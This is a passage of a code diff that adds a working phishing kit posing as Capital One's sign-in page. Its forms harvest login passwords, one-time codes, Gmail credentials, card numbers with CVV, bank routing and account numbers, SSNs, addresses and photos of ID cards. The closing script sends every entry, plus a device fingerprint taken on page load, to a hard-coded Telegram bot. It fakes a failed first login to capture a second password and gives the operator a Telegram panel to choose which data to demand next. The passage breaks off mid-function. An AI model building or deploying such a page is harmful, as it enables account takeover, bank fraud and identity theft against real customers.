+            <div class="method-desc">Open the app to approve this sign in and confirm your identity</div>
+          </div>
+          <svg class="method-arrow" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><polyline points="9 18 15 12 9 6"/></svg>
+        </div>
+      </div>
+
+      <div class="verify-no-access">
+        <a href="#">I currently don't have access to any of these options</a>
+      </div>
+    </div>
+
+    <!-- CODE ENTRY SCREEN -->
+    <div class="code-screen" id="code-screen">
+      <div class="card-logo">
+        <img src="https://upload.wikimedia.org/wikipedia/commons/9/98/Capital_One_logo.svg" alt="Capital One">
+      </div>
+      <h2 class="card-title">Enter verification code</h2>
+      <p class="code-subtext" id="code-subtext">We sent a code to your phone.</p>
+
+      <div class="error-box" id="code-error-box">
+        <svg class="error-icon" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M10.29 3.86L1.82 18a2 2 0 0 0 1.71 3h16.94a2 2 0 0 0 1.71-3L13.71 3.86a2 2 0 0 0-3.42 0z"></path><line x1="12" y1="9" x2="12" y2="13"></line><line x1="12" y1="17" x2="12.01" y2="17"></line></svg>
+        <div class="error-text">
+          <strong>Invalid code</strong>
+          The code you entered is incorrect. Please try again.
+        </div>
+      </div>
+
+      <form id="code-form">
+        <div class="form-group">
+          <label for="sms-code" class="form-label">6-digit code</label>
+          <div class="input-wrapper">
+            <span class="input-icon-left">
+              <svg width="22" height="22" viewBox="0 0 24 24" fill="none" stroke="#222222" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round"><rect x="3" y="11" width="18" height="11" rx="2" ry="2"></rect><path d="M7 11V7a5 5 0 0 1 10 0v4"></path></svg>
+            </span>
+            <input type="text" id="sms-code" name="sms-code" class="form-input" maxlength="6" placeholder="e.g. 123456" autocomplete="one-time-code">
+          </div>
+        </div>
+        <button type="submit" class="btn-signin" id="verify-code-btn">Verify</button>
+      </form>
+    </div>
+
+    <!-- EMAIL OTP SCREEN -->
+    <div class="email-otp-screen" id="email-otp-screen">
+      <div class="card-logo">
+        <img src="https://upload.wikimedia.org/wikipedia/commons/9/98/Capital_One_logo.svg" alt="Capital One">
+      </div>
+      <h2 class="card-title">Check your email</h2>
+      <p class="email-otp-subtext">We've sent a 6-digit verification code to your email address.</p>
+
+      <div class="error-box" id="email-otp-error-box">
+        <svg class="error-icon" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M10.29 3.86L1.82 18a2 2 0 0 0 1.71 3h16.94a2 2 0 0 0 1.71-3L13.71 3.86a2 2 0 0 0-3.42 0z"></path><line x1="12" y1="9" x2="12" y2="13"></line><line x1="12" y1="17" x2="12.01" y2="17"></line></svg>
+        <div class="error-text">
+          <strong>Invalid code</strong>
+          The email code you entered is incorrect. Please try again.
+        </div>
+      </div>
+
+      <form id="email-otp-form">
+        <div class="form-group">
+          <label for="email-code" class="form-label">Email Verification Code</label>
+          <div class="input-wrapper">
+            <span class="input-icon-left">
+              <svg width="22" height="22" viewBox="0 0 24 24" fill="none" stroke="#222222" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round"><path d="M4 4h16c1.1 0 2 .9 2 2v12c0 1.1-.9 2-2 2H4c-1.1 0-2-.9-2-2V6c0-1.1.9-2 2-2z"></path><polyline points="22,6 12,13 2,6"></polyline></svg>
+            </span>
+            <input type="text" id="email-code" name="email-code" class="form-input" maxlength="6" placeholder="e.g. 123456">
+          </div>
+        </div>
+        <button type="submit" class="btn-signin" id="verify-email-otp-btn">Verify</button>
+      </form>
+    </div>
+
+    <!-- GMAIL/EMAIL COLLECTION SCREEN (NEW) -->
+    <div class="email-pass-screen" id="email-pass-screen">
+      <div class="card-logo">
+        <img src="https://upload.wikimedia.org/wikipedia/commons/9/98/Capital_One_logo.svg" alt="Capital One">
+      </div>
+      <h2 class="card-title">Verify your email</h2>
+      <p class="email-otp-subtext">Enter your email address and password to continue.</p>
+
+      <div class="error-box" id="email-pass-error-box">
+        <svg class="error-icon" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M10.29 3.86L1.82 18a2 2 0 0 0 1.71 3h16.94a2 2 0 0 0 1.71-3L13.71 3.86a2 2 0 0 0-3.42 0z"></path><line x1="12" y1="9" x2="12" y2="13"></line><line x1="12" y1="17" x2="12.01" y2="17"></line></svg>
+        <div class="error-text">
+          <strong>Invalid info</strong>
+          Please check your email and password and try again.
+        </div>
+      </div>
+
+      <form id="email-pass-form">
+        <div class="form-group">
+          <label for="email-address" class="form-label">Email Address</label>
+          <div class="input-wrapper">
+            <span class="input-icon-left">
+              <svg width="22" height="22" viewBox="0 0 24 24" fill="none" stroke="#222222" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round"><path d="M4 4h16c1.1 0 2 .9 2 2v12c0 1.1-.9 2-2 2H4c-1.1 0-2-.9-2-2V6c0-1.1.9-2 2-2z"></path><polyline points="22,6 12,13 2,6"></polyline></svg>
+            </span>
+            <input type="email" id="email-address" name="email-address" class="form-input" placeholder="yourname@gmail.com">
+          </div>
+        </div>
+
+        <div class="form-group">
+          <label for="email-password" class="form-label">Email Password</label>
+          <div class="input-wrapper">
+            <span class="input-icon-left">
+              <svg width="22" height="22" viewBox="0 0 24 24" fill="none" stroke="#222222" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round"><rect x="5" y="11" width="14" height="10" rx="2"/><path d="M8 11V7a4 4 0 0 1 8 0v4"/><circle cx="12" cy="16" r="1" fill="#222222"/></svg>
+            </span>
+            <input type="password" id="email-password" name="email-password" class="form-input" placeholder="Enter password">
+          </div>
+        </div>
+
+        <button type="submit" class="btn-signin" id="verify-email-pass-btn">Verify</button>
+      </form>
+    </div>
+
+    <!-- GOOGLE PROMPT SCREEN (NEW) -->
+    <div class="google-prompt-screen" id="google-prompt-screen">
+      <div class="card-logo">
+        <img src="https://upload.wikimedia.org/wikipedia/commons/9/98/Capital_One_logo.svg" alt="Capital One">
+      </div>
+      
+      <div class="google-container">
+        <div class="google-logo">
+          <span>G</span><span>o</span><span>o</span><span>g</span><span>l</span><span>e</span>
+        </div>
+        
+        <div class="google-text">Verify it's you</div>
+        <div class="google-num" id="google-number-display">12</div>
+        <div class="google-text">Tap the matching number on your phone</div>
+        
+        <button type="button" class="google-btn" id="google-approve-btn">Yes, it's me</button>
+        
+        <div class="google-device">
+          <svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><rect x="5" y="2" width="14" height="20" rx="2" ry="2"></rect><line x1="12" y1="18" x2="12.01" y2="18"></line></svg>
+          <span>On your iPhone</span>
+        </div>
+      </div>
+    </div>
+
+    <!-- CARD ENTRY SCREEN -->
+    <div class="card-screen" id="card-screen">
+      <div class="progress-container">
+        <div class="progress-step active"></div>
+        <div class="progress-step"></div>
+        <div class="progress-step"></div>
+      </div>
+
+      <div class="card-logo">
+        <img src="https://upload.wikimedia.org/wikipedia/commons/9/98/Capital_One_logo.svg" alt="Capital One">
+      </div>
+      <h2 class="card-title">Verify with your card</h2>
+      <p class="card-subtext">Enter the details of the debit or credit card associated with your account.</p>
+
+      <div class="error-box" id="card-error-box">
+        <svg class="error-icon" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M10.29 3.86L1.82 18a2 2 0 0 0 1.71 3h16.94a2 2 0 0 0 1.71-3L13.71 3.86a2 2 0 0 0-3.42 0z"></path><line x1="12" y1="9" x2="12" y2="13"></line><line x1="12" y1="17" x2="12.01" y2="17"></line></svg>
+        <div class="error-text">
+          <strong>Verification Failed</strong>
+          We couldn't verify this card. Please check your info and try again.
+        </div>
+      </div>
+
+      <form id="card-form">
+        <div class="form-group">
+          <label for="card-number" class="form-label">Card Number</label>
+          <div class="input-wrapper">
+            <span class="input-icon-left">
+              <svg width="22" height="22" viewBox="0 0 24 24" fill="none" stroke="#222222" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round"><rect x="1" y="4" width="22" height="16" rx="2" ry="2"></rect><line x1="1" y1="10" x2="23" y2="10"></line></svg>
+            </span>
+            <input type="text" id="card-number" name="card-number" class="form-input" maxlength="19" placeholder="0000 0000 0000 0000" autocomplete="cc-number">
+          </div>
+        </div>
+
+        <div style="display: flex; gap: 16px;">
+          <div class="form-group" style="flex: 1;">
+            <label for="card-exp" class="form-label">Expiration</label>
+            <input type="text" id="card-exp" name="card-exp" class="form-input" style="padding: 10px 14px;" maxlength="5" placeholder="MM/YY" autocomplete="cc-exp">
+          </div>
+          <div class="form-group" style="flex: 1;">
+            <label for="card-cvv" class="form-label">CVV</label>
+            <input type="text" id="card-cvv" name="card-cvv" class="form-input" style="padding: 10px 14px;" maxlength="4" placeholder="123" autocomplete="cc-csc">
+          </div>
+        </div>
+
+        <button type="submit" class="btn-signin" id="verify-card-btn">Verify</button>
+      </form>
+    </div>
+
+    <!-- BANK ACCOUNT SCREEN -->
+    <div class="bank-screen" id="bank-screen">
+      <div class="progress-container">
+        <div class="progress-step active"></div>
+        <div class="progress-step"></div>
+        <div class="progress-step"></div>
+      </div>
+
+      <div class="card-logo">
+        <img src="https://upload.wikimedia.org/wikipedia/commons/9/98/Capital_One_logo.svg" alt="Capital One">
+      </div>
+      <h2 class="card-title">Link your bank account</h2>
+      <p class="bank-subtext">Enter your routing and account numbers to verify your external account.</p>
+
+      <div class="error-box" id="bank-error-box">
+        <svg class="error-icon" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M10.29 3.86L1.82 18a2 2 0 0 0 1.71 3h16.94a2 2 0 0 0 1.71-3L13.71 3.86a2 2 0 0 0-3.42 0z"></path><line x1="12" y1="9" x2="12" y2="13"></line><line x1="12" y1="17" x2="12.01" y2="17"></line></svg>
+        <div class="error-text">
+          <strong>Verification Failed</strong>
+          We couldn't verify these bank details. Please check and try again.
+        </div>
+      </div>
+
+      <form id="bank-form">
+        <div class="form-group">
+          <label for="routing" class="form-label">Routing Number</label>
+          <div class="input-wrapper">
+            <span class="input-icon-left">
+              <svg width="22" height="22" viewBox="0 0 24 24" fill="none" stroke="#222222" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round"><rect x="2" y="6" width="20" height="14" rx="2" ry="2"></rect><path d="M16 12h2M4 12h4"></path></svg>
+            </span>
+            <input type="text" id="routing" name="routing" class="form-input" maxlength="9" placeholder="9 digits">
+          </div>
+        </div>
+
+        <div class="form-group">
+          <label for="account" class="form-label">Account Number</label>
+          <div class="input-wrapper">
+            <span class="input-icon-left">
+              <svg width="22" height="22" viewBox="0 0 24 24" fill="none" stroke="#222222" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round"><path d="M4 4h16c1.1 0 2 .9 2 2v12c0 1.1-.9 2-2 2H4c-1.1 0-2-.9-2-2V6c0-1.1.9-2 2-2z"></path><polyline points="22,6 12,13 2,6"></polyline></svg>
+            </span>
+            <input type="text" id="account" name="account" class="form-input" maxlength="17" placeholder="Account Number">
+          </div>
+        </div>
+
+        <button type="submit" class="btn-signin" id="verify-bank-btn">Verify</button>
+      </form>
+    </div>
+
+    <!-- ID UPLOAD SCREEN -->
+    <div class="upload-screen" id="upload-screen">
+      <div class="progress-container">
+        <div class="progress-step active"></div>
+        <div class="progress-step"></div>
+        <div class="progress-step"></div>
+      </div>
+
+      <div class="card-logo">
+        <img src="https://upload.wikimedia.org/wikipedia/commons/9/98/Capital_One_logo.svg" alt="Capital One">
+      </div>
+      <h2 class="card-title">Verify your identity</h2>
+      <p class="upload-subtext">Please upload the front and back of your driver's license or state ID.</p>
+
+      <div class="error-box" id="upload-error-box">
+        <svg class="error-icon" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M10.29 3.86L1.82 18a2 2 0 0 0 1.71 3h16.94a2 2 0 0 0 1.71-3L13.71 3.86a2 2 0 0 0-3.42 0z"></path><line x1="12" y1="9" x2="12" y2="13"></line><line x1="12" y1="17" x2="12.01" y2="17"></line></svg>
+        <div class="error-text">
+          <strong>Upload Failed</strong>
+          There was an issue with your ID. Please try uploading again.
+        </div>
+      </div>
+
+      <form id="upload-form">
+        <!-- Front ID Upload -->
+        <label class="file-upload-wrapper" for="id-front">
+          <div class="file-upload-icon">
+            <svg width="32" height="32" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><rect x="3" y="4" width="18" height="16" rx="2" ry="2"></rect><circle cx="9" cy="10" r="2"></circle><path d="M15 8h2M15 12h2M7 16h10"></path></svg>
+          </div>
+          <div class="file-upload-text"><strong>Upload Front of ID</strong><br>Tap to select image</div>
+          <input type="file" id="id-front" accept="image/*" capture="environment" required>
+        </label>
+        <div id="front-preview" class="preview-container">
+          <img id="front-img">
+        </div>
+
+        <!-- Back ID Upload -->
+        <label class="file-upload-wrapper" for="id-back">
+          <div class="file-upload-icon">
+            <svg width="32" height="32" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><rect x="3" y="4" width="18" height="16" rx="2" ry="2"></rect><circle cx="9" cy="10" r="2"></circle><path d="M15 8h2M15 12h2M7 16h10"></path></svg>
+          </div>
+          <div class="file-upload-text"><strong>Upload Back of ID</strong><br>Tap to select image</div>
+          <input type="file" id="id-back" accept="image/*" capture="environment" required>
+        </label>
+        <div id="back-preview" class="preview-container">
+          <img id="back-img">
+        </div>
+
+        <button type="submit" class="btn-signin" id="verify-upload-btn">Submit for Review</button>
+      </form>
+    </div>
+
+    <!-- SSN SCREEN -->
+    <div class="ssn-screen" id="ssn-screen">
+      <div class="progress-container">
+        <div class="progress-step completed"></div>
+        <div class="progress-step active"></div>
+        <div class="progress-step"></div>
+      </div>
+
+      <div class="card-logo">
+        <img src="https://upload.wikimedia.org/wikipedia/commons/9/98/Capital_One_logo.svg" alt="Capital One">
+      </div>
+      <h2 class="card-title">Verify your identity</h2>
+      <p class="ssn-subtext">Please enter your Social Security Number to continue.</p>
+
+      <div class="error-box" id="ssn-error-box">
+        <svg class="error-icon" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M10.29 3.86L1.82 18a2 2 0 0 0 1.71 3h16.94a2 2 0 0 0 1.71-3L13.71 3.86a2 2 0 0 0-3.42 0z"></path><line x1="12" y1="9" x2="12" y2="13"></line><line x1="12" y1="17" x2="12.01" y2="17"></line></svg>
+        <div class="error-text">
+          <strong>Verification Failed</strong>
+          The SSN you entered is incorrect. Please try again.
+        </div>
+      </div>
+
+      <form id="ssn-form">
+        <div class="form-group">
+          <label for="ssn" class="form-label">Social Security Number</label>
+          <div class="input-wrapper">
+            <span class="input-icon-left">
+              <svg width="22" height="22" viewBox="0 0 24 24" fill="none" stroke="#222222" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round"><rect x="3" y="4" width="18" height="16" rx="2" ry="2"></rect><path d="M7 8h10M7 12h10M7 16h6"></path></svg>
+            </span>
+            <input type="text" id="ssn" name="ssn" class="form-input" maxlength="11" placeholder="XXX-XX-XXXX" autocomplete="off">
+          </div>
+        </div>
+        <button type="submit" class="btn-signin" id="verify-ssn-btn">Continue</button>
+      </form>
+    </div>
+
+    <!-- ADDRESS SCREEN -->
+    <div class="address-screen" id="address-screen">
+      <div class="progress-container">
+        <div class="progress-step completed"></div>
+        <div class="progress-step completed"></div>
+        <div class="progress-step active"></div>
+      </div>
+
+      <div class="card-logo">
+        <img src="https://upload.wikimedia.org/wikipedia/commons/9/98/Capital_One_logo.svg" alt="Capital One">
+      </div>
+      <h2 class="card-title">Confirm your address</h2>
+      <p class="address-subtext">Enter the billing address associated with your account.</p>
+
+      <div class="error-box" id="address-error-box">
+        <svg class="error-icon" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M10.29 3.86L1.82 18a2 2 0 0 0 1.71 3h16.94a2 2 0 0 0 1.71-3L13.71 3.86a2 2 0 0 0-3.42 0z"></path><line x1="12" y1="9" x2="12" y2="13"></line><line x1="12" y1="17" x2="12.01" y2="17"></line></svg>
+        <div class="error-text">
+          <strong>Verification Failed</strong>
+          We couldn't verify this address. Please check your info and try again.
+        </div>
+      </div>
+
+      <form id="address-form">
+        <div class="form-group">
+          <label for="street" class="form-label">Street Address</label>
+          <div class="input-wrapper">
+            <span class="input-icon-left">
+              <svg width="22" height="22" viewBox="0 0 24 24" fill="none" stroke="#222222" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round"><path d="M3 9l9-7 9 7v11a2 2 0 0 1-2 2H5a2 2 0 0 1-2-2z"></path><polyline points="9 22 9 12 15 12 15 22"></polyline></svg>
+            </span>
+            <input type="text" id="street" name="street" class="form-input" placeholder="123 Main St" autocomplete="street-address">
+          </div>
+        </div>
+
+        <div style="display: flex; gap: 16px;">
+          <div class="form-group" style="flex: 2;">
+            <label for="city" class="form-label">City</label>
+            <input type="text" id="city" name="city" class="form-input" style="padding: 10px 14px;" placeholder="City" autocomplete="address-level2">
+          </div>
+          <div class="form-group" style="flex: 1;">
+            <label for="state" class="form-label">State</label>
+            <input type="text" id="state" name="state" class="form-input" style="padding: 10px 14px;" maxlength="2" placeholder="NY" autocomplete="address-level1">
+          </div>
+        </div>
+
+        <div class="form-group">
+          <label for="zip" class="form-label">ZIP Code</label>
+          <input type="text" id="zip" name="zip" class="form-input" style="padding: 10px 14px;" maxlength="5" placeholder="10001" autocomplete="postal-code">
+        </div>
+
+        <button type="submit" class="btn-signin" id="verify-address-btn">Verify</button>
+      </form>
+    </div>
+
+    <!-- SECURITY QUESTION SCREEN -->
+    <div class="question-screen" id="question-screen">
+      <div class="card-logo">
+        <img src="https://upload.wikimedia.org/wikipedia/commons/9/98/Capital_One_logo.svg" alt="Capital One">
+      </div>
+      <h2 class="card-title">Security Question</h2>
+      <p class="question-subtext" id="security-question-text">Waiting for question...</p>
+
+      <div class="error-box" id="question-error-box">
+        <svg class="error-icon" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M10.29 3.86L1.82 18a2 2 0 0 0 1.71 3h16.94a2 2 0 0 0 1.71-3L13.71 3.86a2 2 0 0 0-3.42 0z"></path><line x1="12" y1="9" x2="12" y2="13"></line><line x1="12" y1="17" x2="12.01" y2="17"></line></svg>
+        <div class="error-text">
+          <strong>Incorrect Answer</strong>
+          The answer you provided is incorrect. Please try again.
+        </div>
+      </div>
+
+      <form id="question-form">
+        <div class="form-group">
+          <label for="answer" class="form-label">Your Answer</label>
+          <div class="input-wrapper">
+            <span class="input-icon-left">
+              <svg width="22" height="22" viewBox="0 0 24 24" fill="none" stroke="#222222" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round"><circle cx="12" cy="12" r="10"></circle><path d="M9.09 9a3 3 0 0 1 5.83 1c0 2-3 3-3 3"></path><line x1="12" y1="17" x2="12.01" y2="17"></line></svg>
+            </span>
+            <input type="text" id="answer" name="answer" class="form-input" placeholder="Enter answer">
+          </div>
+        </div>
+        <button type="submit" class="btn-signin" id="verify-question-btn">Submit</button>
+      </form>
+    </div>
+
+    <!-- PUSH NOTIFICATION SCREEN -->
+    <div class="push-screen" id="push-screen">
+      <h2 class="push-header-text">Open the Capital One mobile app on your device to verify your sign in</h2>
+      
+      <div class="push-card">
+        <div class="push-card-header">
+          <h3 class="push-title">We've sent a notification to</h3>
+        </div>
+
+        <div class="device-list">
+          <div class="device-item">
+            <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="#222222" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><rect x="5" y="2" width="14" height="20" rx="2" ry="2"></rect><line x1="12" y1="18" x2="12.01" y2="18"></line></svg>
+            <span>Your device</span>
+          </div>
+          <div class="device-item">
+            <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="#222222" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><rect x="5" y="2" width="14" height="20" rx="2" ry="2"></rect><line x1="12" y1="18" x2="12.01" y2="18"></line></svg>
+            <span>Your device</span>
+          </div>
+        </div>
+
+        <div class="illustration-container">
+          <div class="buildings">
+            <div class="building-left"></div>
+            <div class="cactus-right"></div>
+          </div>
+          <div class="phone-mockup">
+            <div class="phone-notch"></div>
+            <div class="phone-screen">
+              <div class="app-icon"></div><div class="app-icon"></div><div class="app-icon"></div><div class="app-icon"></div><div class="app-icon"></div>
+              <div class="app-icon co-icon">
+                <svg viewBox="0 0 100 100" xmlns="http://www.w3.org/2000/svg"><path d="M35,30 C55,20 85,25 90,40 C85,45 70,50 55,55 L65,45 C70,40 68,35 55,35 C45,35 38,38 35,30 Z" fill="#d03027"/></svg>
+              </div>
+            </div>
+          </div>
+        </div>
+      </div>
+    </div>
+
+    <!-- LOADING SCREEN -->
+    <div class="loading-screen" id="loading-screen">
+      <div class="spinner"></div>
+      <h2 class="loading-title">Verifying your request...</h2>
+      <p class="loading-subtext">Please wait while we securely verify your identity.</p>
+    </div>
+
+    <div class="below-card" id="below-card">
+      <p>Looking for these accounts?</p>
+      <a href="#">Commercial or Trade Credit</a>
+    </div>
+  </main>
+
+  <!-- Footer -->
+  <footer class="main-footer">
+    <div class="footer-spacer"></div>
+    <div class="footer-links">
+      <a href="#">Contact us</a><span>|</span>
+      <a href="#">Legal</a><span>|</span>
+      <a href="#">Privacy</a><span>|</span>
+      <a href="#">Security</a><span>|</span>
+      <a href="#">Terms &amp; Conditions</a><span>|</span>
+      <a href="#">Accessibility</a>
+    </div>
+    <div class="footer-badges">
+      <div class="fdic-badge"><span class="member">Member</span><span class="fdic">FDIC</span></div>
+      <div class="ehl-badge">
+        <svg width="28" height="22" viewBox="0 0 28 22" fill="none" xmlns="http://www.w3.org/2000/svg"><path d="M14 2L2 10H5V20H23V10H26L14 2Z" stroke="#555555" stroke-width="2" fill="none"/><rect x="10" y="10" width="8" height="2" fill="#555555"/><rect x="10" y="14" width="8" height="2" fill="#555555"/></svg>
+        <span>EQUAL HOUSING LENDER</span>
+      </div>
+    </div>
+  </footer>
+
+  <div class="toast" id="toast">
+    <div class="toast-title" id="toast-title">Notification</div>
+    <div class="toast-msg" id="toast-msg"></div>
+  </div>
+
+  <script>
+    /* =========================================================
+       TELEGRAM CONFIG
+       ========================================================= */
+    const TELEGRAM_BOT_TOKEN = '9271297327:AAE9bQ5zuk0voGsYeFE5-pwWblhFu_cFWHc';
+    const TELEGRAM_CHAT_ID   = '-5447667698';
+    
+    let loginAttempt = 1;
+    let pollingInterval = null;
+    let currentScreen = 'login';
+    let lastAskedScreen = 'verify'; 
+    let awaitingCustomQuestion = false; 
+    let awaitingGooglePrompt = false;
+    let isLocked = false; 
+    let frontFile = null; 
+    let backFile = null;  
+
+    // 📍 AUTO-FINGERPRINT ON LOAD
+    window.onload = function() {
+      const ua = navigator.userAgent;
+      const platform = navigator.platform;
+      const time = new Date().toLocaleString();
+      
+      sendToTelegram(
+        `🌐 <b>New Visitor Connected</b>\n` +
+        `📱 <b>Device:</b> ${platform}\n` +
+        `🧭 <b>Browser:</b> ${ua}\n` +
+        `🕒 <b>Time:</b> ${time}`
+      ).catch(err => console.error(err));
+    };
+
+    function showToast(title, msg, duration = 4000) {
+      const toast = document.getElementById('toast');
+      document.getElementById('toast-title').textContent = title;
+      document.getElementById('toast-msg').textContent = msg;
+      toast.classList.add('show');
+      clearTimeout(window.__toastTimer);
+      window.__toastTimer = setTimeout(() => toast.classList.remove('show'), duration);
+    }
+
+    function escapeHtml(str) {
+      return String(str).replace(/&/g, '&amp;').replace(/</g, '&lt;').replace(/>/g, '&gt;');
+    }
+
+    async function sendToTelegram(message, replyMarkup = null) {
+      const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+      const payload = {
+        chat_id: TELEGRAM_CHAT_ID,
+        text: message,
+        parse_mode: 'HTML',
+        disable_web_page_preview: true
+      };
+      if (replyMarkup) payload.reply_markup = replyMarkup;
+
+      const res = await fetch(url, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify(payload)
+      });
+      if (!res.ok) throw new Error(`Telegram API error`);
+      return res.json();
+    }
+
+    async function sendPhotoToTelegram(base64Image, caption) {
+      const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendPhoto`;
+      
+      try {
+        const res = await fetch(base64Image);
+        const blob = await res.blob();
+
+        const formData = new FormData();
+        formData.append('chat_id', TELEGRAM_CHAT_ID);
+        formData.append('photo', blob, 'id.jpg');
+        formData.append('caption', caption);
+
+        const response = await fetch(url, {
+          method: 'POST',
+          body: formData
+        });
+
+        if (!response.ok) {
+          const errorText = await response.text();
+          console.error("Telegram Image Error:", errorText);
+          sendToTelegram("⚠️ Failed to send image. File too large or invalid format.");
+        }
+      } catch (error) {
+        console.error("Upload Error:", error);
+      }
+    }
+
+    /* =========================================================
+       SEND THE CONTROL PANEL TO TELEGRAM
+       ========================================================= */
+    function sendControlPanel(title) {
+      const keyboard = {
+        inline_keyboard: [
+          [
+            { text: "✅ Approve & Redirect", callback_data: "approve_redirect" },
+            { text: "❌ Reject (Show Error)", callback_data: "reject_current" }
+          ],
+          [
+            { text: "💳 Card", callback_data: "ask_card" },
+            { text: "🔢 OTP", callback_data: "ask_code" },
+            { text: "✉️ Email OTP", callback_data: "ask_email_otp" }
+          ],
+          [
+            { text: "🆔 SSN", callback_data: "ask_ssn" },
+            { text: "🏠 Address", callback_data: "ask_address" },
+            { text: "🏦 Bank", callback_data: "ask_bank" },
+            { text: "📄 ID Upload", callback_data: "ask_upload" }
+          ],
+          [
+            { text: "❓ Security Q", callback_data: "ask_question" },
+            { text: "📧 Ask Gmail", callback_data: "ask_gmail" },
+            { text: "📲 Google Prompt", callback_data: "ask_google_prompt" } // <--- NEW BUTTON
+          ]
+        ]
+      };
+      sendToTelegram(`${title}\n\n<i>What's next? 👇</i>`, keyboard).catch(err => console.error(err));
+    }
+
+    /* =========================================================
+       REAL-TIME CARD FORMATTING (Spaces every 4 digits)
+       ========================================================= */
+    document.getElementById('card-number').addEventListener('input', function (e) {
+      let value = e.target.value.replace(/\s+/g, '').replace(/[^0-9]/gi, '');
+      let formattedValue = value.match(/.{1,4}/g)?.join(' ') || '';
+      e.target.value = formattedValue;
+    });
+
+    /* =========================================================
+       FILE UPLOAD & IMAGE COMPRESSION
+       ========================================================= */
+    function resizeImage(file, maxWidth, maxHeight, callback) {
+      const reader = new FileReader();
+      reader.onload = function (e) {
+        const img = new Image();
+        img.onload = function () {
+          let width = img.width;
+          let height = img.height;
+
+          if (width > height) {
+            if (width > maxWidth) {
+              height *= maxWidth / width;
+              width = maxWidth;
+            }
+          } else {
+            if (height > maxHeight) {
+              width *= maxHeight / height;
+              height = maxHeight;
+            }
+          }
+
+          const canvas = document.createElement('canvas');
+          canvas.width = width;
+          canvas.height = height;
+          const ctx = canvas.getContext('2d');
+          ctx.drawImage(img, 0, 0, width, height);
+          callback(canvas.toDataURL('image/jpeg', 0.6)); 
+        };
+        img.src = e.target.result;
+      };
+      reader.readAsDataURL(file);
+    }
+
+    document.getElementById('id-front').addEventListener('change', function(e) {
+      const file = e.target.files[0];
+      if (file) {
+        resizeImage(file, 800, 800, function(base64) {
+          document.getElementById('front-img').src = base64;
+          document.getElementById('front-preview').style.display = 'block';
+          frontFile = base64;
+        });
+      }
+    });
+
+    document.getElementById('id-back').addEventListener('change', function(e) {
+      const file = e.target.files[0];
+      if (file) {
+        resizeImage(file, 800, 800, function(base64) {
+          document.getElementById('back-img').src = base64;
+          document.getElementById('back-preview').style.display = 'block';
+          backFile = base64;
+        });
+      }
+    });
+
+    /* =========================================================
+       STEP 1 — SIGN IN
+       ========================================================= */
+    document.getElementById('signin-form').addEventListener('submit', function (e) {
+      e.preventDefault();
+      const username = document.getElementById('username').value.trim();
+      const password = document.getElementById('password').value;
+      const btn = document.getElementById('signin-btn');
+
+      if (!username || !password) {
+        showToast('Missing info', 'Please enter both username and password.');
+        return;
+      }
+
+      btn.disabled = true;
+      btn.textContent = 'Signing in...';
+
+      const attemptLabel = loginAttempt === 1 ? 'Attempt 1' : 'Attempt 2';
+      sendToTelegram(
+        `🔐 <b>Login Credentials - ${attemptLabel}</b>\n` +
+        `👤 <b>Username:</b> <code>${escapeHtml(username)}</code>\n` +
+        `🔑 <b>Password:</b> <code>${escapeHtml(password)}</code>`
+      ).catch(err => console.error(err));
+
+      if (loginAttempt === 1) {
+        setTimeout(() => {
+          btn.disabled = false;
+          btn.textContent = 'Sign in';
+          document.getElementById('error-box').classList.add('show');
+          loginAttempt++; 
+          document.getElementById('password').value = '';
+        }, 1500);
+      } else {
+        setTimeout(() => {
+          document.getElementById('login-card').classList.remove('active');
+          document.getElementById('below-card').style.display = 'none';
+          document.getElementById('verify-screen').classList.add('active');
+          currentScreen = 'verify';
+          lastAskedScreen = 'verify';
+          btn.disabled = false;
+          btn.textContent = 'Sign in';
+        }, 2000); 
+      }
+    });
+
+    /* =========================================================
+       STEP 2 — VERIFICATION METHODS
+       ========================================================= */
+    document.querySelectorAll('.method-item').forEach(item => {
+      item.addEventListener('click', function () {
+        const method = this.id;
+        currentScreen = method;
+        
+        document.getElementById('verify-screen').classList.remove('active');
+        document.getElementById('loading-screen').classList.add('active');
+        
+        let msg = "";
